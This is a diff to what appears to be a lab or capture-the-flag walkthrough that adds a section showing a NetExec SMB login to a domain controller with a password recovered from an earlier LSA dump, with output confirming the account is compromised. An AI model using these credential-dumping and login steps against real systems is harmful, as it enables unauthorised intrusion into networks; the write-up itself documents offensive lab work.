@@ -595,5 +595,17 @@ Ill then dump LSA
 BrowN!!!2026
 ```
 
-There is a user `b.brown` on the webserver, if this is stored in memory this password will be for that
+There is a user `b.brown` on the webserver, if this is stored in memory this password will be for that user
+
+# Compromising `b.brown`
+
+```python
+❯❯❯ nxc smb dc01.gearvault.local -u b.brown -p 'BrowN!!!2026' 
+SMB         10.0.0.4        445    DC01             [*] Windows 11 / Server 2025 Build 26100 x64 (name:DC01) (domain:gearvault.local) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         10.0.0.4        445    DC01             [+] gearvault.local\b.brown:BrowN!!!2026 
+```
+
+This user is now compromised!
+
+
 
